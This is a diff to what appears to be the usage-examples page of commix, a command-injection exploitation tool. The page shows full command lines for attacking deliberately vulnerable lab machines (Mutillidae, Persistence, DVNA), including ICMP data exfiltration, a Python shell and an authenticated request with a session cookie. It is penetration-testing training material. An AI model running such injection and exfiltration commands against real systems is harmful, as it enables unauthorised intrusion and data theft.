@@ -10,13 +10,18 @@
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.46/mutillidae/index.php?popUpNotificationCode=SL5&page=dns-lookup.php" --data="target_host=127.0.0.1" --headers="Accept-Language:fr\nETag:123\n" --proxy="127.0.0.1:8081"`
 
-#### 4. Exploiting [Persistence](https://www.vulnhub.com/entry/persistence-1,103/) using ICMP exfiltration technique:
+#### 4. Exploiting [Persistence](https://www.vulnhub.com/entry/persistence-1,103/) 
+1. Using ICMP exfiltration technique:
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.8/debug.php" --data="addr=127.0.0.1" --icmp-exfil="ip_src=192.168.178.5,ip_dst=192.168.178.8"`
 
-#### 5. Exploiting [Persistence](https://www.vulnhub.com/entry/persistence-1,103/) using an alternative (python) shell:
+2. Using an alternative (python) shell:
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.8/debug.php" --data="addr=127.0.0.1" --alter-shell="Python"`
+
+#### 5. Exploiting [Damn Vulnerable NodeJS Application (DVNA)](https://github.com/appsecco/dvna):
+
+`root@kali:~/commix# python commix.py --url "http://127.0.0.1:9090/app/ping" --data "address=127.0.0.1" --cookie="connect.sid=s%3AIdvte5ieuGQC5C8jt5aSyUTSF8xZtls8.3fwCVsyypx%2BLGXtiF1JTBrqbmjp%2B29vwKoL0uxcHub8" -v1`
 
 #### 6. Exploiting [Kioptrix: Level 1.1 (#2)](http://www.kioptrix.com/dlvm/Kioptrix_Level_2.rar):
 
